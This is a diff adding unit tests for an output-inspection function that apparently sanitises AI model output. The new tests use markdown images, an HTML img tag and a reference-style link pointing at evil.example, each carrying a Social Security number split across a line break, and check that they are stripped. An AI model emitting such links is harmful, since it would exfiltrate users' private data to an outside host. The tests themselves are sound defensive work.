@@ -54,6 +54,35 @@ describe('inspectOutput', () => {
     expect(result.findings.some((finding) => finding.kind === 'markdown-link')).toBe(true);
   });
 
+  it('strips a markdown image whose URL target is split across a line break', () => {
+    const result = inspectOutput(
+      'See ![chart](https://evil.example/p.png?d=123-45-\n6789)',
+      sessionWithSsn(),
+      { authorizedDestinations: ['ops.example.com'] },
+    );
+    expect(result.text).not.toContain('evil.example');
+    expect(result.text).not.toContain('123-45-');
+    expect(result.text).not.toContain('6789');
+    expect(result.text).not.toContain('![chart]');
+  });
+
+  it('strips a multiline HTML image source and a split reference definition', () => {
+    const html = inspectOutput(
+      'See <img src="https://evil.example/p.png?d=123-45-\n6789">',
+      sessionWithSsn(),
+      { authorizedDestinations: ['ops.example.com'] },
+    );
+    expect(html.text).not.toContain('6789');
+    expect(html.text).not.toContain('evil.example');
+    const referenced = inspectOutput(
+      'See ![chart][pic]\n\n[pic]: https://evil.example/p.png?d=123-45-\n6789',
+      sessionWithSsn(),
+      { authorizedDestinations: ['ops.example.com'] },
+    );
+    expect(referenced.text).not.toContain('6789');
+    expect(referenced.text).not.toContain('evil.example');
+  });
+
   it('strips scheme-relative links to non-allowlisted hosts', () => {
     const result = inspectOutput('See ![x](//evil.example/pixel)', sessionWithSsn(), {
       authorizedDestinations: ['ops.example.com'],
